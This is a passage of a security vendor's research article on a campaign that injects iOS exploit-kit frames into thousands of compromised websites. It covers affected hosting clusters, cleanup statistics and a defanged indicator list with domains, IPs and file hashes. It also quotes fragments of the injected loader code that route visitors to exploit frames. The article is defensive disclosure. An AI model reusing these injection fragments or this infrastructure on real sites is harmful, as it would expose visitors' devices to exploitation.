+<p>At <code>186.241.66[.]37</code>, <code>scriptcachehub[.]com/adm/login</code> serves a Chinese-language admin console branded "Wecode". It is a build of the shared REC ADM exploit-kit console family described in our <a href="/research/ios-manager-rec-adm-coruna-darksword-consoles/">consoles investigation</a>, modified to add a six-digit one-time passcode (TOTP) step. Front-end code comments on the login page state that each operator session uses a one-time login ticket and sends repeated submissions back to a decoy login form. A companion gate on the same server, <code>nav.scriptcachehub[.]com</code>, is titled "THRESHOLD" and asks for a six-character pass key and a four-digit captcha at <code>/api/verify</code> before returning a single-use <code>login_url</code>.</p>
+<p>In addition to injecting compromised business sites, the operator runs 26 lure hosts of its own (24 look-alike domains and two bare IP addresses) across AROSSCLOUD servers (<code>186.241.79[.]230</code>, <code>38.14.248[.]181</code> and <code>103.112.97[.]37</code>, plus <code>pumpfun[.]cc</code>), including <code>ironafrica[.]cc</code> (channel <code>A.M.GX</code>), <code>hive-hash[.]cc</code> (channel <code>G.W.IR</code>) and <code>luckyminer01[.]cc</code> through <code>luckyminer04[.]cc</code> (channel <code>X.C.ST</code>).</p>
+<h3 id="compromised-servers-outside-globalso-and-smaller-channels">Compromised servers outside globalso and smaller channels</h3>
+<p>Beyond globalso's fleet and adjacent <code>/24</code> ranges, 130 <code>Z.M.LI</code> hosts have no link to globalso. Across both routers, 381 more compromised hosts run on 20 smaller channels, led by 299 Chinese lottery sites on QuickPacket (mostly on <code>typescripthub</code> channel <code>Q.G.PO</code>). Rescanning co-hosted domains on those servers shows the same writer working across unrelated environments, from whole-server compromises down to single sites:</p>
+<table>
+<thead>
+<tr>
+<th scope="col">Cluster</th>
+<th scope="col">Network and host</th>
+<th scope="col">Extent injected</th>
+<th scope="col">Injection shape</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td data-label="Cluster">realstep (Korean site builder)</td>
+<td data-label="Network and host">Korea Telecom (<code>14.63.163[.]107</code>)</td>
+<td data-label="Extent injected">All 12 answering (20 total on IP)</td>
+<td data-label="Injection shape">Whole server breached; builder's other 128 sites clean</td>
+</tr>
+<tr>
+<td data-label="Cluster">Super Tech STL group</td>
+<td data-label="Network and host">Super Tech STL, Ghana (<code>41.191.96[.]73</code>)</td>
+<td data-label="Extent injected">20 of 28 sites (including Ghana Gas)</td>
+<td data-label="Injection shape">Whole cPanel server; <code>/24</code> neighbours clean</td>
+</tr>
+<tr>
+<td data-label="Cluster">esino / ezsino CMS</td>
+<td data-label="Network and host">PUMO, Taiwan (<code>223.27.48[.]19</code>)</td>
+<td data-label="Extent injected">22 of 62 domains</td>
+<td data-label="Injection shape">One shared <code>templates/beach-blue</code> file (<code>&lt;?php echo ... ?&gt;</code> written into a non-PHP template and leaked as literal text); 40 company sites clean</td>
+</tr>
+<tr>
+<td data-label="Cluster">Korean web agency</td>
+<td data-label="Network and host">SMILESERV (<code>115.68.168.0/24</code>)</td>
+<td data-label="Extent injected">22 of 3,714 sites across 10 servers</td>
+<td data-label="Injection shape">Per-site injections across agency Gnuboard CMS / <code>onoff-builder-bridge</code> clients</td>
+</tr>
+</tbody>
+</table>
+<p>Other sites on shared hosting were injected individually without touching neighbouring tenants, including <code>nairobichamber.co[.]ke</code> (<code>typescripthub</code> channel <code>K.K.QV</code> on Host Africa, where 84 other sites on the same server stayed clean).</p>
+<p>Follow-up checks on 13 December 2026 also linked <code>203.8.201[.]67</code>, the earliest <code>Z.M.LI</code> host recorded in web indexes on 2 December, to a second compromised publisher server in Uttar Pradesh, India. <code>203.8.201[.]67</code> is an unpatched IIS 7.5 "Epaper API" host on the network of Jagran Prakashan Limited (publisher of <em>Dainik Jagran</em>), while <code>dealinitiation.amarujala[.]com</code> (<code>139.167.70[.]152</code>) is an exposed Apache 2.2 / PHP 7.0 internal IT helpdesk portal ("Sahyog") for rival Hindi newspaper group Amar Ujala, also indexed with the injection on 2 December. Both legacy servers remained infected on 13 December and carried the same pair of <code>Z.M.LI</code> payloads: the appended <code>__wf_frame</code> tag and a standalone <code>/zml.js</code> script at web root (<code>747</code> and <code>748</code> bytes, identical <code>__wf_Z.M.LI</code> code apart from a trailing newline). Live rescans on 13 December confirmed both publishers' main news websites (<code>www.amarujala.com</code> and <code>www.jagran.com</code>) and neighbouring servers in their IP blocks stayed clean.</p>
+<p>The same day, scans found another multi-host <code>Z.M.LI</code> compromise in India at Christ University (<code>christuniversity[.]in</code>), running on <code>nginx/1.20.1</code> servers at <code>103.105.225[.]156</code> and <code>111.93.136[.]248</code>. Live checks confirmed the same <code>__wf_frame</code> injection across nine distinct hostnames: <code>christuniversity[.]in</code> (on its root page, <code>/switcher-html.html</code> and fallback error paths), <code>cubr[.]in</code>, and seven subdomains (<code>lavasa.</code>, <code>alumni.</code>, <code>online.</code>, <code>ncr.</code>, <code>byc.</code>, <code>brc.</code> and <code>test.christuniversity[.]in</code>). Ten other checked campus hosts (<code>cjcib.in</code>, <code>christpucr.org</code> and eight <code>christuniversity.in</code> subdomains) served clean pages.</p>
+<h2 id="impact">Impact</h2>
+<p>By 13:41 UTC on 11 December 2026, channel <code>Z.M.LI</code> spanned 5,918 exposed hosts across 380 <code>/24</code> subnets, including 1,316 that loaded the poisoned <code>6-btn-1.js</code> script. In wider web indexes, 3,828 of 12,187 indexed HTML responses carrying the globalso cache footer contained the <code>weifile</code> snippet. That rough one-third share counts indexed documents across multiple crawl dates and is separate from distinct host counts. All of these numbers measure site and server exposure: victim iPhones report back to the operator's <code>Wecode</code> console, so confirmed device compromises are not visible from outside.</p>
+<p>Cleanup across globalso's fleet stayed partial. Clean rescans from 8 to 11 December carry freshly regenerated globalso cache footers (<code>"Globalso Cache file was created..."</code>), whereas infected sites keep older cache files timestamped from October, November, early December or earlier. On 10 December, a browser rescan of 400 sampled victims showed EGIHosting had restored stock 136-to-146-byte nginx error pages after 02:04 UTC on 8 December, while every sampled host at Vault Host, HostPapa and Alibaba US stayed infected.</p>
+<p>A second random sample of 400 <code>Z.M.LI</code> hosts fetched over raw HTTP on 11 December found 200 still injected, 194 clean and 6 unreachable. Because a raw HTTP fetch inspects the returned HTML directly without running external scripts in a browser, the two samples differ in collection method as well as date. Even so, the split at EGIHosting was stark: every sampled bare IP was clean (0 of 123), yet 89 of 91 sampled customer websites still served injected static cache files.</p>
+<figure><img src="/research/globalso-zmli-ios-exploit-breach/globalso-cleanup-by-provider.webp" width="1400" height="780" alt="Horizontal stacked bar chart of 400 randomly sampled Z.M.LI hosts fetched over raw HTTP on 11 December 2026 showing 0 of 123 EGIHosting bare IPs injected, 0 of 16 H4Y hosts injected, 62 of 111 Tencent Cloud hosts injected, 89 of 91 EGIHosting customer sites still injected, and 100% of responding HostPapa (11/11), Vault Host (10/10), Alibaba CN (6/6) and Enzu (5/5) hosts still injected." loading="lazy"><figcaption>Figure 2: Cleanup status by hosting provider across 400 randomly sampled Z.M.LI hosts fetched on 11 December 2026. Source: Ohey live HTTP rescan.</figcaption></figure>
+<p>At 13:41 UTC on 11 December 2026, all five core components remained live: both routers (<code>qd.scriptcachehub[.]com</code> and <code>qd.typescripthub[.]com</code>), the DarkSword iOS 18 frame (<code>aj.scriptcachehub[.]com/next-chain/frame.html</code>), the Wecode console (<code>scriptcachehub[.]com/adm/login</code>), and the poisoned <code>6-btn-1.js</code> file on <code>ecdn6.globalso[.]com</code>.</p>
+<h2 id="indicators-of-compromise-iocs">Indicators of compromise (IOCs)</h2>
+<h3 id="network-indicators">Network indicators</h3>
+<p>Operator routers, DarkSword frame hosts and admin consoles tied to this campaign:</p>
+<table>
+<thead>
+<tr>
+<th scope="col">Indicator</th>
+<th scope="col">Address / ASN</th>
+<th scope="col">Role</th>
+<th scope="col">First / active seen</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td data-label="Indicator"><code>scriptcachehub[.]com</code></td>
+<td data-label="Address / ASN"><code>186.241.66[.]37</code> (AS400619)</td>
+<td data-label="Role">Wecode operator console (<code>/adm/login</code>)</td>
+<td data-label="First / active seen">2026-12-01</td>
+</tr>
+<tr>
+<td data-label="Indicator"><code>qd.scriptcachehub[.]com</code></td>
+<td data-label="Address / ASN"><code>186.241.66[.]37</code> (AS400619)</td>
+<td data-label="Role">Router (7 channels including <code>Z.M.LI</code>)</td>
+<td data-label="First / active seen">2026-12-02</td>
+</tr>
+<tr>
+<td data-label="Indicator"><code>aj.scriptcachehub[.]com</code></td>
+<td data-label="Address / ASN"><code>186.241.66[.]37</code> (AS400619)</td>
+<td data-label="Role">iOS 18 DarkSword chain (<code>/next-chain/frame.html</code>)</td>
+<td data-label="First / active seen">2026-12-10</td>
+</tr>
+<tr>
+<td data-label="Indicator"><code>adm.scriptcachehub[.]com</code></td>
+<td data-label="Address / ASN"><code>186.241.66[.]37</code> (AS400619)</td>
+<td data-label="Role">Console redirect</td>
+<td data-label="First / active seen">2026-12-01</td>
+</tr>
+<tr>
+<td data-label="Indicator"><code>nav.scriptcachehub[.]com</code></td>
+<td data-label="Address / ASN"><code>186.241.66[.]37</code> (AS400619)</td>
+<td data-label="Role">THRESHOLD pass-key gate (<code>/api/verify</code>)</td>
+<td data-label="First / active seen">2026-12-10</td>
+</tr>
+<tr>
+<td data-label="Indicator"><code>ca4p13b0iulw24y[.]icu</code>, <code>g1e9cnvdr4nityn[.]icu</code></td>
+<td data-label="Address / ASN"><code>186.241.66[.]37</code> (AS400619)</td>
+<td data-label="Role">DarkSword <code>/next-chain/frame.html</code></td>
+<td data-label="First / active seen">2026-11-27</td>
+</tr>
+<tr>
+<td data-label="Indicator"><code>qd.typescripthub[.]com</code></td>
+<td data-label="Address / ASN"><code>103.112.97[.]105</code> (AS400619)</td>
+<td data-label="Role">Predecessor router (13 channels)</td>
+<td data-label="First / active seen">2026-11-17</td>
+</tr>
+<tr>
+<td data-label="Indicator"><code>aj.typescripthub[.]com</code>, <code>adm.typescripthub[.]com</code></td>
+<td data-label="Address / ASN"><code>103.112.97[.]105</code> (AS400619)</td>
+<td data-label="Role">Predecessor iOS 18 host and admin redirect</td>
+<td data-label="First / active seen">2026-11-17</td>
+</tr>
+</tbody>
+</table>
+<p>Seventeen additional 15-character <code>.icu</code> domains on <code>103.112.97[.]105</code> serve the same 4,904-byte DarkSword <code>/next-chain/frame.html</code> file:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="text"><code><span class="line"><span>20hk6kyjca7dg69[.]icu</span></span>
+<span class="line"><span>2whcg8c7y2hnvty[.]icu</span></span>
+<span class="line"><span>30krubju1dfpds9[.]icu</span></span>
+<span class="line"><span>47wy5ngzul2dfjl[.]icu</span></span>
+<span class="line"><span>6f17mdd8vzki5o8[.]icu</span></span>
+<span class="line"><span>7fs6ykkmeetvzco[.]icu</span></span>
+<span class="line"><span>b4bchm8h92o3bnt[.]icu</span></span>
+<span class="line"><span>c512l53wklxd6g6[.]icu</span></span>
+<span class="line"><span>lgxklbgqojd0qx5[.]icu</span></span>
+<span class="line"><span>ncrhs4rgw10p0uo[.]icu</span></span>
+<span class="line"><span>ntudakvh55dpndc[.]icu</span></span>
+<span class="line"><span>oj0p0prcubv3fd2[.]icu</span></span>
+<span class="line"><span>rheetlan446qu9p[.]icu</span></span>
+<span class="line"><span>rwfed7fg8h9b90h[.]icu</span></span>
+<span class="line"><span>sa8o30vilxyddm5[.]icu</span></span>
+<span class="line"><span>splflu3jk8hpf6u[.]icu</span></span>
+<span class="line"><span>usyjbmzvbldtgxq[.]icu</span></span></code></pre>
+<p>Operator-run lure hosts on AROSSCLOUD (AS400619):</p>
+<table>
+<thead>
+<tr>
+<th scope="col">Address</th>
+<th scope="col">Lure hosts</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td data-label="Address"><code>186.241.79[.]230</code></td>
+<td data-label="Lure hosts"><code>galaagame[.]cc</code>, <code>globalinktrade[.]cc</code>, <code>hdfcsec[.]cc</code>, <code>ironafrica[.]cc</code>, <code>ironafrica[.]com</code>, <code>luckyminer[.]cc</code>, <code>luckyminer01[.]cc</code> through <code>luckyminer04[.]cc</code></td>
+</tr>
+<tr>
+<td data-label="Address"><code>38.14.248[.]181</code></td>
+<td data-label="Lure hosts"><code>38.14.248[.]181</code>, <code>aeromall[.]icu</code>, <code>contract8[.]work</code>, <code>elclasificado[.]icu</code>, <code>hive-hash[.]cc</code>, <code>indiaa[.]top</code>, <code>lianliwork[.]top</code>, <code>m.danawo[.]top</code>, <code>mineshop[.]top</code>, <code>mintybrook[.]icu</code>, <code>rabbitio[.]top</code>, <code>replicawrist[.]top</code>, <code>sofascoree[.]top</code>, <code>tempb[.]work</code></td>
+</tr>
+<tr>
+<td data-label="Address"><code>103.112.97[.]37</code></td>
+<td data-label="Lure hosts"><code>103.112.97[.]37</code></td>
+</tr>
+<tr>
+<td data-label="Address">Unresolved in scan record</td>
+<td data-label="Lure hosts"><code>pumpfun[.]cc</code></td>
+</tr>
+</tbody>
+</table>
+<p>Compromised CDN asset paths (all pointing to the same replaced origin file by 11 December 2026):</p>
+<ul>
+<li><code>hxxps://ecdn6.globalso[.]com/upload/m/file/2024-09/6-btn-1.js</code></li>
+<li><code>hxxps://ecdn6-nc.globalso[.]com/upload/m/file/2024-09/6-btn-1.js</code></li>
+<li><code>hxxps://file.cdnfile[.]io/upload/m/file/2024-09/6-btn-1.js</code></li>
+</ul>
+<h3 id="file-hashes-sha-256">File hashes (SHA-256)</h3>
+<p>SHA-256 hashes of the injected scripts, router files, console page, error stubs and the clean reference file:</p>
+<table>
+<thead>
+<tr>
+<th scope="col">SHA-256</th>
+<th scope="col">Bytes</th>
+<th scope="col">Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td data-label="SHA-256"><code>61a17ab80596d99c85a40a3cca4c401b24e64d0ed45359ab6940eb5df30a6110</code></td>
+<td data-label="Bytes">1,093</td>
+<td data-label="Description">Injected <code>6-btn-1.js</code> (<code>ecdn6.globalso[.]com</code>)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>0b654cb751f1673310757c8bc3828667916e0477049da060e4d95e987ff8a0cb</code></td>
+<td data-label="Bytes">628</td>
+<td data-label="Description">Clean original <code>6-btn-1.js</code> reference</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>b5ae59005cf596f30b5a2f58adfb679986e0355d4f479acd6eb0ba54a8c1139a</code></td>
+<td data-label="Bytes">4,272</td>
+<td data-label="Description"><code>weifile.html</code> router (<code>qd.scriptcachehub[.]com</code>)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>65f36adef5e3dbbe2dbd81be62085555d8c629dcde581dd809810801db831346</code></td>
+<td data-label="Bytes">47,726</td>
+<td data-label="Description">Stock Coruna <code>index.js</code> stage loader</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>399a93d73ca6be986385e8d6712a098a95c6a4cd4bad27c58ee3a401cf506ada</code></td>
+<td data-label="Bytes">5,517</td>
+<td data-label="Description">DarkSword <code>/next-chain/frame.html</code> (<code>aj.scriptcachehub[.]com</code>)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>b86b663ca967656570ff579d417585c24cb6d10f82e5712b12f0c9d9a579fe34</code></td>
+<td data-label="Bytes">4,926</td>
+<td data-label="Description">Wecode console <code>/adm/login</code> page</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>10dbab0e2d36797bf9cb45c971250f92e41d8c4650c6f43dc28f0a6bc2732ca5</code></td>
+<td data-label="Bytes">824</td>
+<td data-label="Description">Injected nginx 404 stub (341 fleet addresses)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>9921f3fd558fa138aee2e10ee62498e71f7d90c7e2eb79393ac4c74f35ce230e</code></td>
+<td data-label="Bytes">822</td>
+<td data-label="Description">Injected nginx 410 stub (240 fleet addresses)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>fd2805c8e118a243aa4e52c45b396bcee9bddcadea0e2b8025d17500361dff22</code></td>
+<td data-label="Bytes">832</td>
+<td data-label="Description">Injected nginx 403 stub (149 fleet addresses)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>2c0574d079c18eb0709c734632596319919a26b097ba0dfcecbc5f3839c1d930</code></td>
+<td data-label="Bytes">365</td>
+<td data-label="Description">Injected static-iframe nginx 404 (192 addresses and preview hosts)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>6f6f382a8857741a1f627684b8eafc95d5fbd3c5dd73a522cdee91e698b60f93</code></td>
+<td data-label="Bytes">4,904</td>
+<td data-label="Description">DarkSword <code>/next-chain/frame.html</code> on the 19 <code>.icu</code> hosts</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>bd3974beba48f6790a01ccc3495bdf64800a28aba3beadbc44ed14300f116ae5</code></td>
+<td data-label="Bytes">748</td>
+<td data-label="Description">Standalone <code>/zml.js</code> (<code>__wf_Z.M.LI</code> script, <code>dealinitiation.amarujala[.]com</code>)</td>
+</tr>
+<tr>
+<td data-label="SHA-256"><code>85b50a627c3bf49332dfaebe695e5eef8e17dc09c3ff6147bd6a3806a260cda3</code></td>
+<td data-label="Bytes">747</td>
+<td data-label="Description">Standalone <code>/zml.js</code> (<code>__wf_Z.M.LI</code> script, <code>203.8.201[.]67</code>)</td>
+</tr>
+</tbody>
+</table>
+<h3 id="page-and-router-strings">Page and router strings</h3>
+<p>Strings observed in the injected page snippets and the <code>weifile.html</code> router:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="text"><code><span class="line"><span>getElementById("__wf_frame")</span></span>
+<span class="line"><span>getElementById("wf_frame")</span></span>
+<span class="line"><span>["qd","scriptcachehub","com"].join(".")</span></span>
+<span class="line"><span>/weifile/weifile.html?c=Z.M.LI&amp;vt=</span></span>
+<span class="line"><span>e.data==="wf_ok"</span></span>
+<span class="line"><span>window.parent.postMessage('wf_ok', '*')</span></span>
+<span class="line"><span>var dsDomain = 'hxxps://aj.scriptcachehub[.]com';</span></span>
+<span class="line"><span>dsUrl.replace(/^https:\/\//, 'x-safari-https://')</span></span></code></pre>
+<h3 id="compromised-hosting-netblocks">Compromised hosting netblocks</h3>
+<p>Third-party hosting <code>/24</code> ranges holding 100 or more compromised customer sites and bare-IP nginx stubs (note that <code>43.135.137[.]172</code> is a shared front hosting thousands of clean non-globalso domains alongside the 299 affected globalso sites):</p>
+<table>
+<thead>
+<tr>
+<th scope="col">Netblock</th>
+<th scope="col">Network</th>
+<th scope="col">Affected hosts</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td data-label="Netblock"><code>43.135.137.0/24</code></td>
+<td data-label="Network">AS132203 Tencent Cloud (mostly shared front <code>43.135.137[.]172</code>)</td>
+<td data-label="Affected hosts">299</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>82.21.190.0/24</code></td>
+<td data-label="Network">AS397373 H4Y Technologies</td>
+<td data-label="Affected hosts">167</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>50.118.161.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">154</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>104.164.84.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">148</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>104.165.34.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">147</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>50.117.98.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">147</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>104.164.83.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">141</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>23.228.94.0/24</code></td>
+<td data-label="Network">AS46573 Vault Host</td>
+<td data-label="Affected hosts">124</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>23.228.97.0/24</code></td>
+<td data-label="Network">AS36352 HostPapa</td>
+<td data-label="Affected hosts">122</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>50.117.111.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">116</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>50.117.43.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">112</td>
+</tr>
+<tr>
+<td data-label="Netblock"><code>45.38.25.0/24</code></td>
+<td data-label="Network">AS18779 EGIHosting</td>
+<td data-label="Affected hosts">104</td>
+</tr>
+</tbody>
+</table>
+</div></div><aside class="rs-toc"><nav aria-label="On this page"><p class="rs-toc-title">On this page</p><ul><li><a href="#key-takeaways">Key takeaways</a></li><li><a href="#timeline">Timeline</a></li><li><a href="#how-the-compromise-happened">How the compromise happened</a></li><li><a href="#technical-analysis">Technical analysis</a></li><li><a href="#impact">Impact</a></li><li><a href="#indicators-of-compromise-iocs">Indicators of compromise (IOCs)</a></li></ul></nav><div class="rs-toc-cta"><p class="rs-toc-cta-title">Live feed</p><p>Track iOS exploit kits hourly in the blocklists, API, portal and MCP.</p><a class="plain-link" href="/trial/?plan=ti">Evaluate Ohey</a></div></aside></div><section class="rs-author wrap" aria-labelledby="rs-author-heading"><img src="/research/authors/kirk.webp" alt="Matt Kirkland" width="400" height="400" loading="lazy"><div><h2 id="rs-author-heading">About the author</h2><p><a href="/research/authors/kirk/">Matt Kirkland (Kirk)</a> is the founder of Ohey and researches malware, compromised websites and the infrastructure behind them.</p></div></section></article><section class="end-note-section end-note-lavender"><div class="end-note wrap"><div><h2>Track iOS exploit kits <em>live.</em></h2></div><div class="end-action-group"><p>Run the live feed, API and analyst portal against your own traffic. You get the same data a customer gets, with a setup link sent once we check your request, usually the same business day.</p><div class="end-note-actions"><a class="end-action" href="/trial/?plan=ti">Evaluate Ohey</a><a class="end-action end-action-outline" href="/pricing/">See plans and pricing</a></div></div></div></section><section class="rs-more wrap" aria-labelledby="rs-more-heading"><h2 id="rs-more-heading">More reading</h2><div class="rs-more-grid"><a class="rs-more-card" href="/research/top-100k-web-threats-december-2026/"><img src="/research/top-100k-web-threats-december-2026/hero-768.webp" alt="" width="768" height="512" loading="lazy"><span class="rs-meta">Research, 13 December 2026</span><strong>We scanned the top 100k websites and found a telecom breach</strong></a><a class="rs-more-card" href="/research/ios-manager-rec-adm-coruna-darksword-consoles/"><img src="/research/ios-manager-rec-adm-coruna-darksword-consoles/hero-768.webp" alt="" width="768" height="512" loading="lazy"><span class="rs-meta">Research, 2 December 2026</span><strong>IOS-Manager and REC ADM: consoles draining hacked iPhones</strong></a><a class="rs-more-card" href="/research/coruna-darksword-philippine-casino-network/"><img src="/research/coruna-darksword-philippine-casino-network/hero-768.webp" alt="" width="768" height="512" loading="lazy"><span class="rs-meta">Research, 25 November 2026</span><strong>3,821 Philippine casino sites frame Coruna and DarkSword</strong></a><a class="rs-more-card" href="/threats/ios-exploits/coruna/"><span class="rs-more-panel" aria-hidden="true"><span class="logo">ohey.</span><span>Coruna</span></span><span class="rs-meta">Kit page</span><strong>Coruna: iOS 13 to 17 exploit kit in hidden frames</strong></a><a class="rs-more-card" href="/threats/ios-exploits/darksword/"><span class="rs-more-panel" aria-hidden="true"><span class="logo">ohey.</span><span>DarkSword</span></span><span class="rs-meta">Kit page</span><strong>DarkSword: the iOS 18 exploit kit and its routers</strong></a><a class="rs-more-card" href="/threats/ios-exploits/"><span class="rs-more-panel" aria-hidden="true"><span class="logo">ohey.</span><span>iOS exploit kits</span></span><span class="rs-meta">Threat page</span><strong>iOS exploit kits: hidden frames, Coruna and DarkSword</strong></a></div></section><dialog class="rs-lightbox" aria-label="Enlarged figure"><form method="dialog"><button>Close</button></form></dialog></main><footer class="site-footer wrap"><div class="footer-grid"><div class="footer-brand"><a class="logo" href="/"><span class="logo-word">ohey.</span> <span class="logo-sub">Threat Intelligence</span><span class="visually-hidden"> home</span></a><p class="footer-tagline">Evidence-backed web threat feeds, honeypot telemetry and analyst tools.</p><a class="back-to-top" href="#top">Back to top</a></div><nav class="footer-col" aria-label="Products"><span class="footer-heading">Products</span><a href="/products/">All products</a> <a href="/products/blocklists/">Blocklists and RPZ</a> <a href="/products/threat-intelligence/">Threat intelligence and API</a> <a href="/products/scanner/">Analyst portal</a> <a href="/products/honeypots/">Honeypot telemetry</a> <a href="/pricing/">Pricing</a></nav><nav class="footer-col" aria-label="Research"><span class="footer-heading">Research</span><a href="/research/">Articles and reports</a> <a href="/threats/">Web threats</a> <a href="/threats/clickfix/commands/">ClickFix command tracker</a> <a href="/threats/etherhiding/contracts/">EtherHiding contract tracker</a> <a class="rss-link rss-link-labeled" href="/research/rss.xml" title="Research RSS feed"><svg viewBox="0 0 24 24" width="20" height="20" aria-hidden="true"><rect width="24" height="24" rx="5" fill="#f78422"></rect><circle cx="6.5" cy="17.5" r="2.2" fill="#fff"></circle><path d="M4.3 10.4a9.3 9.3 0 0 1 9.3 9.3M4.3 5.2a14.5 14.5 0 0 1 14.5 14.5" fill="none" stroke="#fff" stroke-width="2.6" stroke-linecap="round"></path></svg><span>Research RSS</span></a> <a class="rss-link rss-link-labeled" href="/threats/rss.xml" title="Web threats RSS feed"><svg viewBox="0 0 24 24" width="20" height="20" aria-hidden="true"><rect width="24" height="24" rx="5" fill="#f78422"></rect><circle cx="6.5" cy="17.5" r="2.2" fill="#fff"></circle><path d="M4.3 10.4a9.3 9.3 0 0 1 9.3 9.3M4.3 5.2a14.5 14.5 0 0 1 14.5 14.5" fill="none" stroke="#fff" stroke-width="2.6" stroke-linecap="round"></path></svg><span>Web threats RSS</span></a></nav><nav class="footer-col" aria-label="Developers and company"><span class="footer-heading">Access and company</span><a href="/docs/">API docs</a> <a href="/portal/">Portal</a> <a href="/trial/?plan=ti">Evaluate Ohey</a> <a href="/about/">About Ohey</a> <a href="/contact/">Contact</a> <a href="/privacy/">Privacy policy</a> <a href="/terms/">Terms of service</a></nav></div></footer><!-- A file, not inline: the /docs/ CSP allows only same-origin scripts. --><script src="/assets/menu.js" defer></script><!-- Cloudflare Web Analytics: cookieless page views and Core Web Vitals. --><script defer src="https://static.cloudflareinsights.com/beacon.min.js" data-cf-beacon="{&quot;token&quot;: &quot;fe116b46fd8047a2bbcdaac076c4d42e&quot;}"></script></body></html><script type="module" src="/scripts/research-lightbox.js"></script>
